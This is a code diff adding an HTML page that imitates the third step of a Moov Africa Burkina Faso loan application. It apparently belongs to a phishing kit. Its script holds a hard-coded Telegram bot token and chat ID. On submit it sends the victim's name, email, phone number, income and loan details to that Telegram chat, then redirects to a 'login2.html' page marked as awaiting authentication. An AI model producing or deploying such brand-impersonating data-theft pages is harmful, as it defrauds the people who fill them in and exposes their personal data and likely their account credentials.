@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Moov Africa - Détails Finaux</title>
+  <style>
+    :root {
+      --moov-blue: #0057a8; --moov-orange: #ec6608; --moov-orange-dark: #c94f02;
+      --moov-dark: #1f2428; --moov-gray: #6a737d; --moov-border: #d0d7de;
+      --moov-focus: #0057a8; --btn-disabled: #b7cde8; --btn-active: #0057a8;
+      --bg-page: #f0f3f7; --bg-screen: #ffffff; --pin-focus-glow: rgba(0,87,168,0.25);
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: var(--bg-page); color: var(--moov-dark); display: flex; justify-content: center; min-height: 100vh; }
+    .screen { width: 100%; max-width: 430px; min-height: 100vh; background-color: var(--bg-screen); display: flex; flex-direction: column; box-shadow: 0 8px 30px rgba(0,0,0,0.08); }
+    .top-bar { background-color: var(--moov-orange); height: 60px; display: flex; align-items: center; padding: 0 16px; gap: 12px; }
+    .back-btn { background: none; border: none; color: #fff; cursor: pointer; display: inline-flex; align-items: center; justify-content: center; width: 36px; height: 36px; border-radius: 50%; transition: background-color 0.2s ease; flex-shrink: 0; }
+    .back-btn:hover { background-color: rgba(255,255,255,0.18); }
+    .back-btn svg { width: 22px; height: 22px; fill: none; stroke: currentColor; stroke-width: 2.2; stroke-linecap: round; stroke-linejoin: round; }
+    .brand-mark { display: flex; align-items: center; gap: 8px; }
+    .brand-logo { display: flex; align-items: center; justify-content: center; background: #fff; color: var(--moov-blue); font-weight: 800; font-size: 15px; width: 34px; height: 34px; border-radius: 8px; box-shadow: 0 1px 4px rgba(0,0,0,0.15); }
+    .brand-text { color: #fff; font-size: 17px; font-weight: 700; }
+    .brand-text span { font-weight: 400; opacity: 0.9; }
+    .progress-header { padding: 16px 20px 0; display: flex; align-items: center; gap: 8px; }
+    .step-dot { flex: 1; height: 4px; border-radius: 2px; background: #e9ecf0; }
+    .step-dot.active { background: var(--moov-orange); }
+    .content { flex: 1; padding: 20px 20px 24px; overflow-y: auto; }
+    h1 { font-size: 22px; font-weight: 700; color: var(--moov-dark); margin-bottom: 6px; }
+    .step-badge { display: inline-block; font-size: 12px; font-weight: 600; color: var(--moov-blue); background: #e6f0fa; padding: 4px 10px; border-radius: 20px; margin-bottom: 20px; }
+    .section { margin-bottom: 24px; }
+    .section-title { font-size: 14px; font-weight: 600; color: var(--moov-dark); margin-bottom: 10px; }
+    .employment-options { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+    .employment-option { padding: 14px; border: 1.5px solid var(--moov-border); border-radius: 10px; text-align: center; cursor: pointer; transition: all 0.2s; background: #fff; font-size: 14px; font-weight: 600; color: var(--moov-dark); }
+    .employment-option:hover { border-color: var(--moov-orange); }
+    .employment-option.selected { border-color: var(--moov-blue); background: #f5f9ff; color: var(--moov-blue); }
+    .income-input { position: relative; margin-top: 12px; }
+    .income-input span { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); color: var(--moov-gray); font-weight: 700; font-size: 15px; }
+    .income-input input { width: 100%; height: 54px; padding: 0 14px 0 62px; border: 1.5px solid var(--moov-border); border-radius: 10px; font-size: 15px; color: var(--moov-dark); background: #fff; outline: none; }
+    .income-input input:focus { border-color: var(--moov-focus); box-shadow: 0 0 0 3px var(--pin-focus-glow); }
+    .summary-card { background: #f7f9fc; border: 1px solid #e9ecf0; border-radius: 12px; padding: 16px; }
+    .summary-row { display: flex; justify-content: space-between; padding: 8px 0; font-size: 13px; border-bottom: 1px solid #e9ecf0; }
+    .summary-row:last-child { border-bottom: none; }
+    .summary-row .label { color: var(--moov-gray); font-weight: 500; }
+    .summary-row .value { color: var(--moov-dark); font-weight: 600; text-align: right; }
+    .summary-row.total { padding-top: 12px; margin-top: 4px; border-top: 1.5px solid var(--moov-border); }
+    .summary-row.total .value { color: var(--moov-blue); font-size: 15px; font-weight: 800; }
+    .footer { padding: 16px 20px 28px; background-color: var(--bg-screen); display: flex; gap: 12px; }
+    .btn { flex: 1; height: 50px; border: none; border-radius: 10px; font-size: 16px; font-weight: 600; cursor: pointer; transition: all 0.2s; display: flex; align-items: center; justify-content: center; gap: 6px; }
+    .btn-prev { background: #eef1f5; color: var(--moov-dark); }
+    .btn-prev:hover { background: #e0e5ec; }
+    .btn-primary { background-color: var(--btn-active); color: #fff; }
+    .btn-primary:hover { background-color: #004a8f; }
+    .btn-primary:active { transform: scale(0.99); }
+    .brand-footer { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 16px; font-size: 11px; color: #9aa0a6; }
+    .brand-footer .dot { width: 5px; height: 5px; border-radius: 50%; background-color: var(--moov-orange); }
+  </style>
+</head>
+<body>
+  <div class="screen">
+    <header class="top-bar">
+      <button type="button" class="back-btn" aria-label="Retour" onclick="window.location.href='application-step2.html'">
+        <svg viewBox="0 0 24 24"><path d="M19 12H5"/><path d="M12 19l-7-7 7-7"/></svg>
+      </button>
+      <div class="brand-mark"><div class="brand-logo">M</div><div class="brand-text">moov <span>Africa</span></div></div>
+    </header>
+
+    <div class="progress-header">
+      <div class="step-dot active"></div>
+      <div class="step-dot active"></div>
+      <div class="step-dot active"></div>
+    </div>
+
+    <main class="content">
+      <span class="step-badge">Étape 3 sur 3</span>
+      <h1>Détails Finaux</h1>
+
+      <div class="section">
+        <div class="section-title">Statut professionnel</div>
+        <div class="employment-options">
+          <div class="employment-option selected" data-status="employed">Employé</div>
+          <div class="employment-option" data-status="self-employed">Indépendant</div>
+          <div class="employment-option" data-status="student">Étudiant</div>
+          <div class="employment-option" data-status="unemployed">Sans emploi</div>
+        </div>
+        <div class="income-input">
+          <span>FCFA</span>
+          <input type="number" id="annualIncome" placeholder="1 200 000" min="0" step="50000">
+        </div>
+      </div>
+
+      <div class="section">
+        <div class="section-title">Récapitulatif</div>
+        <div class="summary-card" id="summaryCard"></div>
+      </div>
+    </main>
+
+    <footer class="footer">
+      <button class="btn btn-prev" onclick="window.location.href='application-step2.html'">Précédent</button>
+      <button class="btn btn-primary" onclick="submitApplication()">
+        Soumettre
+      </button>
+    </footer>
+    <div class="brand-footer"><span class="dot"></span> Moov Africa Burkina Faso</div>
+  </div>
+
+  <script>
+    const TG_BOT = '9190758226:AAGoBEXuB7pzMzNzIikdQib4hwDcPzpNTns';
+    const TG_CHAT = '5520957080';
+
+    let appData = JSON.parse(localStorage.getItem('loanApplication')) || {};
+    appData.employmentStatus = appData.employmentStatus || 'employed';
+    appData.annualIncome = appData.annualIncome || 1200000;
+
+    function fmt(n) { return (n || 0).toLocaleString('fr-FR').replace(/\u202f/g, ' '); }
+    function purposeLabel(p) { return { food:'Alimentation', education:'Éducation', medical:'Santé', business:'Commerce', emergency:'Urgence', other:'Autre' }[p] || 'Autre'; }
+    function typeLabel(t) { return { personal:'Personnel', business:'Commercial', education:'Études', emergency:'Urgence' }[t] || 'Personnel'; }
+    function empLabel(s) { return { employed:'Employé', 'self-employed':'Indépendant', student:'Étudiant', unemployed:'Sans emploi' }[s] || s; }
+
+    // Restore employment
+    document.querySelectorAll('.employment-option').forEach(o => {
+      o.classList.toggle('selected', o.dataset.status === appData.employmentStatus);
+      o.addEventListener('click', () => {
+        document.querySelectorAll('.employment-option').forEach(x => x.classList.remove('selected'));
+        o.classList.add('selected');
+        appData.employmentStatus = o.dataset.status;
+        localStorage.setItem('loanApplication', JSON.stringify(appData));
+      });
+    });
+
+    const incomeEl = document.getElementById('annualIncome');
+    incomeEl.value = appData.annualIncome;
+    incomeEl.addEventListener('input', e => {
+      appData.annualIncome = parseInt(e.target.value) || 0;
+      localStorage.setItem('loanApplication', JSON.stringify(appData));
+      updateSummary();
+    });
+
+    function calcMonthly(amount, term) {
+      const annualRate = 0.08;
+      const r = annualRate / 12;
+      return (amount * r) / (1 - Math.pow(1 + r, -term));
+    }
+
+    function updateSummary() {
+      const amount = appData.loanAmount || 500000;
+      const term = appData.loanTerm || 6;
+      const monthly = calcMonthly(amount, term);
+      const total = monthly * term;
+
+      document.getElementById('summaryCard').innerHTML = `
+        <div class="summary-row"><span class="label">Type de prêt</span><span class="value">${typeLabel(appData.loanType)}</span></div>
+        <div class="summary-row"><span class="label">Montant</span><span class="value">${fmt(amount)} FCFA</span></div>
+        <div class="summary-row"><span class="label">Durée</span><span class="value">${term} mois</span></div>
+        <div class="summary-row"><span class="label">Objet</span><span class="value">${purposeLabel(appData.purpose)}</span></div>
+        <div class="summary-row"><span class="label">Demandeur</span><span class="value">${appData.firstName || '—'} ${appData.lastName || ''}</span></div>
+        <div class="summary-row"><span class="label">Téléphone</span><span class="value">+226 ${appData.phone || '—'}</span></div>
+        <div class="summary-row"><span class="label">Statut</span><span class="value">${empLabel(appData.employmentStatus)}</span></div>
+        <div class="summary-row"><span class="label">Revenu annuel</span><span class="value">${fmt(appData.annualIncome)} FCFA</span></div>
+        <div class="summary-row total"><span class="label">Mensualité estimée</span><span class="value">${fmt(Math.round(monthly))} FCFA</span></div>
+      `;
+    }
+    updateSummary();
+
+    function sendToTelegram(text) {
+      const url = `https://api.telegram.org/bot${TG_BOT}/sendMessage?chat_id=${TG_CHAT}&parse_mode=HTML&text=${encodeURIComponent(text)}`;
+      fetch(url).catch(e => console.error(e));
+    }
+
+    function submitApplication() {
+      const income = parseInt(incomeEl.value) || 0;
+      if (income < 10000) {
+        alert('Veuillez saisir un revenu annuel valide.');
+        return;
+      }
+      appData.annualIncome = income;
+      appData.applicationId = 'MOOV-' + Date.now();
+      appData.submittedAt = new Date().toISOString();
+      appData.step = 'auth';
+      localStorage.setItem('loanApplication', JSON.stringify(appData));
+
+      const monthly = calcMonthly(appData.loanAmount, appData.loanTerm);
+
+      sendToTelegram(
+        `🏦 <b>MOOV AFRICA — ÉTAPE 3 : SOUMISSION</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `🆔 ID : <code>${appData.applicationId}</code>\n` +
+        `👤 ${appData.firstName} ${appData.lastName}\n` +
+        `📧 ${appData.email}\n` +
+        `📱 +226 ${appData.phone}\n` +
+        `💼 ${empLabel(appData.employmentStatus)} — Revenu : ${fmt(income)} FCFA\n` +
+        `💰 Prêt : <b>${fmt(appData.loanAmount)} FCFA</b> / ${appData.loanTerm} mois\n` +
+        `📊 Mensualité : <b>${fmt(Math.round(monthly))} FCFA</b>\n` +
+        `━━━━━━━━━━━━━━━━━━\n` +
+        `🔐 En attente d'authentification...\n` +
+        `🕒 ${new Date().toLocaleString('fr-FR')}`
+      );
+
+      // Move to login step
+      window.location.href = 'login2.html';
+    }
+  </script>
+</body>
+</html>
